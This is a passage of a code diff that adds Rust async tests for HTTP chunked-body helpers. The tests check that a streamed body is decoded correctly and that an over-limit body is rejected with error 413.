+        let (prefix, rem, done) = read_chunked_prefix(&mut cr, b"", 100, 16).await.unwrap();
+        assert!(!done);
+        assert_eq!(prefix, c1);
+
+        let (mut uw, mut ur) = tokio::io::duplex(256);
+        write_chunk(&mut uw, &prefix).await.unwrap();
+        stream_chunked_tail(&mut cr, &mut uw, &rem, prefix.len(), 100).await.unwrap();
+        drop(uw);
+
+        let decoded = read_chunked_body(&mut ur, b"", 100).await.unwrap();
+        let mut expected = Vec::new();
+        expected.extend_from_slice(&c1);
+        expected.extend_from_slice(&c2);
+        expected.extend_from_slice(&c3);
+        assert_eq!(decoded, expected);
+
+        let (mut cw2, mut cr2) = tokio::io::duplex(256);
+        cw2.write_all(&wire).await.unwrap();
+        drop(cw2);
+        let (p2, r2, d2) = read_chunked_prefix(&mut cr2, b"", 40, 16).await.unwrap();
+        assert!(!d2);
+        let (mut uw2, _ur2) = tokio::io::duplex(256);
+        assert_eq!(stream_chunked_tail(&mut cr2, &mut uw2, &r2, p2.len(), 40).await.unwrap_err(), 413);
     }
 }
